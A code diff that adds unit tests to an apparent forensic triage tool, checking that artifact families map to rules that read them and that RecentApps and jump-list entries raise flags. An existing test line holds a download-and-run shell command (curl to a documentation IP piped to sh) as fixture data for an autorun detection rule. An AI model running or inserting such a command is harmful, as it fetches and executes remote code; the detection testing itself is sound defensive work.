@@ -26,6 +26,8 @@ from rapidtriage.artifacts.windows.execution.shimcache import (
     build_shimcache_schema_entry_record,
 )
 from rapidtriage.artifacts.windows.registry import WindowsRegistryProvider
+from rapidtriage.core.triage_rules import RULE_CLASSES
+from rapidtriage.core.triage_rules.catalog import load_catalog
 from rapidtriage.core.triage_rules.engine import (
     FLAGS_FILE_NAME,
     TriageInputs,
@@ -305,6 +307,37 @@ class LinuxServiceTests(unittest.TestCase):
         found = [flag["evidence"] for flag in flags["antiforensics.linux_autorun_runs_something_changeable"]]
         self.assertEqual([item["command"] for item in found], ["/bin/sh -c 'curl http://203.0.113.9/a | sh'"])
         self.assertEqual([item["schedule"] for item in found], ["multi-user.target"])
+
+class CatalogueCoverageTests(unittest.TestCase):
+    #: Families whose own rows name no executable: the listed rules read other rows of the same subject.
+    NO_READER = {"antiforensics", "archive", "superfetch"}
+
+    def test_a_family_lists_only_rules_that_read_its_rows(self) -> None:
+        """The catalogue offers each listed rule as a filter: one that reads no row type of the family is always 0."""
+        for family in load_catalog().families:
+            types = family.get("types") or []
+            if not types or family["id"] in self.NO_READER:
+                continue
+            for rule_id in family.get("rules") or []:
+                selector = RULE_CLASSES[rule_id].selector
+                kinds = selector.kinds or {""}
+                self.assertTrue(
+                    any(selector.accepts("artifacts", kind, name) for kind in kinds for name in types) or "analysis" in selector.collections,
+                    f"{family['id']}: {rule_id}",
+                )
+
+    def test_recent_apps_and_jump_lists_reach_their_rules(self) -> None:
+        """RecentApps LastAccessedTime is a run; a jump list entry holds the shell link of MS-SHLLINK with its DriveType."""
+        app = {"executable_path": r"C:\Users\kim\Downloads\x.exe", "last_run_at": "2017-05-01T10:00:00Z", "timestamp": "2017-05-01T10:00:00Z"}
+        entry = {"target_path": r"E:\plans.pdf", "drive_type_name": "removable", "volume_serial_number": "1234-ABCD"}
+        flags, _ = run_rows(
+            {
+                "windows-registry": [{"artifact_type": "recent-apps-entry", "path": "NTUSER.DAT", "details": app}],
+                "recent-files": [{"artifact_type": "jumplist-entry", "path": "x.automaticDestinations-ms", "details": entry}],
+            }
+        )
+        self.assertEqual(flags["execution.suspicious_path"][0]["evidence"]["last_run_at"], "2017-05-01T10:00:00Z")
+        self.assertEqual(flags["lnk.removable_target"][0]["evidence"]["target"], r"E:\plans.pdf")
 
 
 if __name__ == "__main__":
